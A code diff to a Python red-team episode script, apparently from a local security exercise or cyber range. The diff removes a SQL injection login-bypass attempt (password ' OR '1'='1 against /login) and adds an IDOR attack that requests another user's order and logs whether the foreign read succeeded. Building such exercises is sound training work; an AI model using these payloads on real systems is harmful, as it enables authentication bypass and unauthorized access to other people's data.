@@ -10,30 +10,29 @@ def utc_now_iso() -> str:
     return datetime.now(timezone.utc).isoformat().replace("+00:00", "Z")
 
 
+def resolve_metrics_url(metrics_base_url: str | None = None) -> str:
+    return metrics_base_url or os.getenv("METRICS_URL") or os.getenv("METRICS_BASE_URL", "http://localhost:8000")
+
+
 def run_red_episode(
     episode_id: str = "ep-0001",
     site: str = "shop",
     app_base_url: str | None = None,
     metrics_base_url: str | None = None,
+    viewer_user_id: int = 1,
+    target_order_id: int = 202,
 ) -> dict[str, object]:
     app_url = app_base_url or os.getenv("APP_BASE_URL", "http://localhost:5000")
-    metrics_url = metrics_base_url or os.getenv("METRICS_BASE_URL", "http://localhost:8000")
-    target = "/login"
-    payload = {"username": "admin", "password": "' OR '1'='1"}
+    metrics_url = resolve_metrics_url(metrics_base_url)
+    target = f"/orders/{target_order_id}"
+    headers = {"X-Request-ID": f"{episode_id}-red"}
 
-    emit_event(
-        metrics_url,
-        {
-            "ts": utc_now_iso(),
-            "episode_id": episode_id,
-            "actor": "red",
-            "site": site,
-            "action": "exploit",
-            "meta": {"attack": "sqli", "target": target, "phase": "start"},
-        },
+    response = requests.get(
+        app_url.rstrip("/") + target,
+        params={"user_id": viewer_user_id},
+        headers=headers,
+        timeout=10,
     )
-
-    response = requests.post(app_url.rstrip("/") + target, data=payload, timeout=10)
 
     emit_event(
         metrics_url,
@@ -44,10 +43,12 @@ def run_red_episode(
             "site": site,
             "action": "exploit",
             "meta": {
-                "attack": "sqli",
+                "attack": "idor",
                 "target": target,
-                "phase": "result",
+                "viewer_user_id": viewer_user_id,
+                "target_order_id": target_order_id,
                 "http_status": response.status_code,
+                "foreign_read_succeeded": response.status_code == 200,
             },
         },
     )
@@ -58,4 +59,3 @@ def run_red_episode(
 if __name__ == "__main__":
     result = run_red_episode()
     print("[RED]", result)
-
